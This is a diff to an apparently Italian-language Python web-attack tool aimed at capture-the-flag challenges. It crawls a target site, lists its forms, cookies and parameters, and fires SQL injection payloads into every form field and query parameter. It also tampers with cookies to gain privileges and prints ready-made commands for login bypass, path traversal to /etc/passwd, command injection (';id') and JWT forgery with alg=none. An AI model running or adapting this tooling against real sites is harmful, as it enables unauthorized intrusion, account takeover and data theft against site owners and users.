@@ -262,6 +262,12 @@ def crawl(start, depth=2, cap=25):
     return pages, flags, frags
 
 
+def _attr(tag, name):
+    """Valore di un attributo HTML, con o senza apici (name="x" / name='x' / name=x)."""
+    m = re.search(name + r'''\s*=\s*(?:"([^"]*)"|'([^']*)'|([^\s>]+))''', tag, re.I)
+    return next((g for g in m.groups() if g is not None), None) if m else None
+
+
 def inventory(pages):
     """Censisce tutti gli input controllabili trovati nel crawl:
     cookie (dal server e dal JS), parametri di query, campi dei form."""
@@ -286,25 +292,33 @@ def inventory(pages):
         raw = re.findall(r'<form\b[^>]*>', b, re.I)
         inner = re.findall(r'<form\b[^>]*>(.*?)</form>', b, re.I | re.S)
         for tag, inr in zip(raw, inner):
-            m = re.search(r'action=["\']([^"\']*)', tag, re.I)
-            action = urllib.parse.urljoin(p["url"], m.group(1)) if (m and m.group(1)) else p["url"]
+            ar = _attr(tag, "action")
+            action = urllib.parse.urljoin(p["url"], ar) if ar else p["url"]
             if urllib.parse.urlsplit(action).netloc not in ("", host):
                 continue  # form che invia a un terzo: ignora
-            mm = re.search(r'method=["\']([^"\']*)', tag, re.I)
-            method = (mm.group(1) if mm else "POST").upper()
+            method = (_attr(tag, "method") or "GET").upper()  # default HTML: GET
             fields = []
             for inp in re.findall(r'<(?:input|textarea|select)\b[^>]*>', inr, re.I):
-                nm = re.search(r'name=["\']([^"\']+)', inp, re.I)
+                nm = _attr(inp, "name")
                 if not nm:
                     continue
-                ty = re.search(r'type=["\']([^"\']+)', inp, re.I)
-                va = re.search(r'value=["\']([^"\']*)', inp, re.I)
-                fields.append((nm.group(1), (ty.group(1).lower() if ty else "text"),
-                               va.group(1) if va else ""))
+                fields.append((nm, (_attr(inp, "type") or "text").lower(),
+                               _attr(inp, "value") or ""))
             if fields:
                 forms.append({"action": action, "method": method, "fields": fields})
     return {"cookies": cookies, "jsck": [n for n in sorted(jsck) if n not in cnames],
             "params": params, "forms": forms, "jshits": _js_hits(bigjs) if bigjs else []}
+
+
+_SKIP_FIELD = {"hidden", "submit", "button", "file", "image", "reset"}
+
+
+def _submit(form, data, note):
+    """Invia un form rispettando il metodo: GET -> query string, POST -> body."""
+    if form["method"] == "GET":
+        sep = "&" if "?" in form["action"] else "?"
+        return http(form["action"] + sep + urllib.parse.urlencode(data), note=note)
+    return http(form["action"], data=data, note=note)
 
 
 def attack_elevate(start, inv, got):
@@ -329,14 +343,12 @@ def attack_elevate(start, inv, got):
             if got:
                 return got
     for f in inv["forms"]:
-        base_data = {n: val for n, _, val in f["fields"]}
+        base_data = {n: val for n, _, val in f["fields"]}  # tiene hidden/CSRF al loro valore
         for (n, ty, val) in f["fields"]:
-            if ty == "password":
+            if ty in _SKIP_FIELD or ty == "password":
                 continue
             for nv in elevate(val):
-                data = dict(base_data, **{n: nv})
-                _, hh, bb, _ = http(f["action"], data=data, method=f["method"],
-                                    note=f"form {n}={nv}")
+                _, hh, bb, _ = _submit(f, dict(base_data, **{n: nv}), f"form {n}={nv}")
                 _scan_resp(grab, bb, hh, f"form {n}={nv}")
                 if got:
                     return got
@@ -348,27 +360,28 @@ SQLI_PAYLOADS = ["admin'-- -", "admin' OR '1'='1", "' OR 1=1-- -", "admin'#",
 
 
 def attack_sqli(inv, got):
-    """SQL injection su login (bypass) e su ogni parametro di query."""
+    """SQL injection su OGNI campo di form (incl. password e campo singolo) e su
+    ogni parametro di query. Tiene i campi hidden/CSRF al loro valore originale."""
     grab = _grab(got)
     for f in inv["forms"]:
-        names = [n for n, _, _ in f["fields"]]
-        pw = next((n for n, ty, _ in f["fields"] if ty == "password"), None)
-        if not pw:
-            continue
-        userf = next((n for n in names if n != pw), "username")
+        base = {n: val for n, _, val in f["fields"]}
+        targets = [n for n, ty, _ in f["fields"] if ty not in _SKIP_FIELD]
         for p in SQLI_PAYLOADS:
-            data = {n: "x" for n in names}
-            data[userf], data[pw] = p, "x"
-            _, hh, bb, _ = http(f["action"], data=data, method=f["method"] or "POST",
-                                note=f"SQLi login {userf}={p}")
-            _scan_resp(grab, bb, hh, f"sqli login {p}")
-            if got:
-                return got
+            for t in targets:                       # un campo alla volta (incl. password)
+                _, hh, bb, _ = _submit(f, dict(base, **{t: p}), f"sqli {t}={p}")
+                _scan_resp(grab, bb, hh, f"sqli {t}={p}")
+                if got:
+                    return got
+            if len(targets) >= 2:                   # login: payload in tutti i campi
+                _, hh, bb, _ = _submit(f, dict(base, **{t: p for t in targets}), f"sqli all={p}")
+                _scan_resp(grab, bb, hh, f"sqli all={p}")
+                if got:
+                    return got
     for (bu, k), v in list(inv["params"].items()):
         for p in SQLI_PAYLOADS:
             u = bu + "?" + urllib.parse.urlencode({k: p})
-            _, _, bb, _ = http(u, note=f"SQLi {k}={p}")
-            grab(bb, f"sqli {k}")
+            _, hh, bb, _ = http(u, note=f"sqli {k}={p}")
+            _scan_resp(grab, bb, hh, f"sqli {k}={p}")
             if got:
                 return got
     return got
@@ -1028,96 +1041,86 @@ def _alternatives(url, inv, frags):
     alts = []
 
     if frags:
-        alts.append({"t": "Flag spezzata: trova e unisci i pezzi",
-            "term": ["Scarica ogni risorsa e cerca la flag:",
-                     f"  curl -k -s '{base}' | grep -i flag",
-                     "  per ogni file .js/.css linkato:  curl -k -s <url-file> | grep -i flag",
-                     "Pezzi gia' trovati: " + "   ".join(frags)],
-            "chrome": ["F12 -> tab Elements: leggi i commenti HTML  <!-- ... -->",
-                       "F12 -> tab Sources: apri i file .js e .css e cerca 'flag' con Ctrl+F",
-                       "Tasto destro -> 'Visualizza sorgente pagina' per i commenti",
-                       "Unisci i pezzi: inizia con flag{  e finisce con }"]})
+        alts.append({"t": "Flag spezzata: unisci i pezzi",
+            "term": [f"curl -k -s '{base}' | grep -i flag",
+                     "ripeti su ogni file .js/.css linkato",
+                     "unisci i pezzi:  " + "  ".join(frags)],
+            "chrome": ["Elements: leggi i commenti  <!-- ... -->",
+                       "Sources: apri i .js/.css e cerca 'flag' (Ctrl+F)",
+                       "unisci i pezzi tra  flag{  e  }"]})
 
     if inv["jshits"]:
         cipher = next((v for k, v in inv["jshits"] if v.startswith("U2FsdGVk")), None)
         key = next((v for k, v in inv["jshits"] if k not in ("flag", "blob base64?")), None)
-        chrome = ["F12 -> tab Sources: apri il file .js e leggi la funzione di login/check",
-                  "F12 -> tab Console: richiama a mano le funzioni del sito con i valori giusti"]
-        if cipher and key:
-            chrome.insert(1, f"F12 -> Console, incolla:  AES_decrypt('{cipher}', '{key}')")
+        chrome = ["Sources: apri il .js e leggi la funzione di check"]
+        chrome.append(f"Console:  AES_decrypt('{cipher}', '{key}')" if (cipher and key)
+                      else "Console: richiama le funzioni del sito coi valori giusti")
         alts.append({"t": "Logica lato client (JavaScript / crypto)",
-            "term": ["Scarica e leggi il JS linkato nella pagina:",
-                     f"  curl -k -s '{base}<nome-file>.js'",
-                     "Cerca chiavi/segreti:  ... | grep -iE 'secret|key|pass|flag|aes'"],
+            "term": [f"curl -k -s '{base}<file>.js' | grep -iE 'secret|key|pass|flag|aes'"],
             "chrome": chrome})
 
     allck = [n for n, _ in inv["cookies"] if not _SESS_CK.match(n)] + list(inv["jsck"])
     if allck:
         n = allck[0]
         alts.append({"t": f"Cookie / permessi  (cookie: {', '.join(allck)})",
-            "term": ["Rimanda la pagina con il cookie cambiato:",
-                     f"  curl -k -i -b '{n}=admin' '{base}'",
-                     "Prova anche:  true , 1 , un numero grande (99999999)",
-                     "Se il valore e' base64: decodificalo, cambialo, ricodificalo"],
-            "chrome": ["F12 -> tab Application -> Storage -> Cookies -> seleziona il sito",
-                       f"  doppio clic sul valore di '{n}', scrivi admin/true/1/99999999, poi F5",
-                       f"In alternativa F12 -> Console:  document.cookie='{n}=admin'  poi ricarica"]})
+            "term": [f"curl -k -i -b '{n}=admin' '{base}'",
+                     "prova anche:  true / 1 / 99999999  (se e' base64: decodifica, cambia, ricodifica)"],
+            "chrome": ["Application -> Cookies: seleziona il sito",
+                       f"doppio clic su '{n}', scrivi admin, poi F5",
+                       f"oppure Console:  document.cookie='{n}=admin'"]})
 
-    login = next((f for f in inv["forms"]
-                  if any(ty == "password" for _, ty, _ in f["fields"])), None)
-    if login:
-        pw = next(nm for nm, ty, _ in login["fields"] if ty == "password")
-        userf = next((nm for nm, _, _ in login["fields"] if nm != pw), "username")
-        alts.append({"t": "Login: bypass con SQL injection",
-            "term": ["Manda il login con il payload nel campo utente:",
-                     f"  curl -k -i -d \"{userf}=admin'-- -&{pw}=x\" '{login['action']}'",
-                     "Payload alternativi:   ' OR '1'='1    admin'#"],
-            "chrome": ["Nel form di login del sito scrivi nel campo utente:  admin'-- -",
-                       "  (password qualsiasi) e invia",
-                       "F12 -> tab Network: clic sulla richiesta del login -> tasto destro"
-                       " -> 'Edit and Resend' per ritoccare i campi"]})
+    if inv["forms"]:
+        f = next((x for x in inv["forms"]
+                  if any(ty == "password" for _, ty, _ in x["fields"])), inv["forms"][0])
+        fnames = [n for n, ty, _ in f["fields"] if ty not in _SKIP_FIELD]
+        parts = [f'--data-urlencode "{n}=' + ("admin\'-- -" if ty not in _SKIP_FIELD else val) + '"'
+                 for n, ty, val in f["fields"] if ty != "submit" and ty != "button"]
+        verb = "-G " if f["method"] == "GET" else ""
+        cmd = f"curl -k -i {verb}'{f['action']}' " + " ".join(parts)
+        alts.append({"t": f"Form / login  (campi: {', '.join(fnames) or '-'})",
+            "term": [cmd,
+                     "se non va, cambia payload:  ' OR '1'='1   oppure   admin'#"],
+            "chrome": ["compila ogni campo con  admin'-- -  e invia",
+                       "Network: tasto destro sulla richiesta -> 'Edit and Resend'"]})
 
     if inv["params"]:
         bu, k = next(iter(inv["params"]))
         plist = ", ".join(kk for _, kk in inv["params"])
         alts.append({"t": f"Parametri nell'URL  (param: {plist})",
-            "term": [f"SQLi:       ./cysec sqli '{bu}?{k}=1'",
-                     f"File/LFI:   curl -k -s '{bu}?{k}=../../../../etc/passwd'",
-                     f"Comandi:    curl -k -s '{bu}?{k}=;id'"],
-            "chrome": ["Cambia il valore del parametro nella barra degli indirizzi e invia",
-                       "F12 -> tab Network: trova la richiesta -> 'Edit and Resend'"
-                       " e modifica il parametro"]})
+            "term": [f"./cysec sqli '{bu}?{k}=1'",
+                     f"curl -k -s '{bu}?{k}=../../../../etc/passwd'",
+                     f"curl -k -s '{bu}?{k}=;id'"],
+            "chrome": ["cambia il parametro nella barra degli indirizzi",
+                       "Network: tasto destro sulla richiesta -> 'Edit and Resend'"]})
 
     jwtc = next((c for c in _cj if (c.value or "").startswith("eyJ")
                  and (c.value or "").count(".") >= 2), None)
     if jwtc:
         alts.append({"t": f"Token JWT  (cookie {jwtc.name})",
-            "term": [f"./cysec jwt '{jwtc.value}'",
-                     "  (decodifica e riforgia con alg=none o chiave debole)"],
-            "chrome": ["F12 -> Application -> Cookies: copia il valore del cookie",
-                       "F12 -> Console per leggerlo:  atob('<parte centrale tra i due punti>')",
-                       "Cambia i claim (es. \"role\":\"admin\"), rimetti il cookie da Application, F5"]})
+            "term": [f"./cysec jwt '{jwtc.value}'"],
+            "chrome": ["Application -> Cookies: copia il cookie",
+                       "Console:  atob('<parte centrale>')  per leggerlo",
+                       "cambia i claim (role:admin), rimettilo, F5"]})
 
-    alts.append({"t": "Header e risposta (flag nascoste negli header)",
-        "term": [f"curl -k -i '{base}'", "  guarda TUTTE le righe di header, non solo il body"],
-        "chrome": ["F12 -> tab Network -> clic sulla pagina -> sezione 'Headers'"
-                   " -> 'Response Headers'"]})
-    alts.append({"t": "Esplora il sito (link, pagine e file nascosti)",
+    alts.append({"t": "Header della risposta",
+        "term": [f"curl -k -i '{base}'  (guarda TUTTI gli header, non solo il body)"],
+        "chrome": ["Network: clic sulla pagina -> 'Response Headers'"]})
+    alts.append({"t": "Esplora link e file nascosti",
         "term": [f"./cysec spider '{url}'", f"curl -k -s '{base}robots.txt'"],
-        "chrome": ["F12 -> tab Sources: guarda l'albero dei file del sito",
-                   "Barra indirizzi:  /robots.txt  e apri i path elencati"]})
+        "chrome": ["Sources: guarda l'albero dei file",
+                   "barra indirizzi:  /robots.txt  e apri i path elencati"]})
     return alts
 
 
 def _print_alt(i, a):
-    """Stampa i passi dettagliati di un'alternativa: terminale + Chrome DevTools."""
+    """Passi numerati dell'alternativa scelta: prima terminale, poi Chrome (F12)."""
     print(f"\n--- {i}) {a['t']} ---")
-    print("  [ Da terminale ]")
-    for s in a["term"]:
-        print(f"    {s}")
-    print("  [ Da Chrome: F12 = Strumenti per sviluppatori ]")
-    for s in a["chrome"]:
-        print(f"    {s}")
+    print("  Da terminale:")
+    for j, s in enumerate(a["term"], 1):
+        print(f"    {j}. {s}")
+    print("  Da Chrome (tasto F12 = Strumenti per sviluppatori):")
+    for j, s in enumerate(a["chrome"], 1):
+        print(f"    {j}. {s}")
 
 
 def t_auto(url=None):
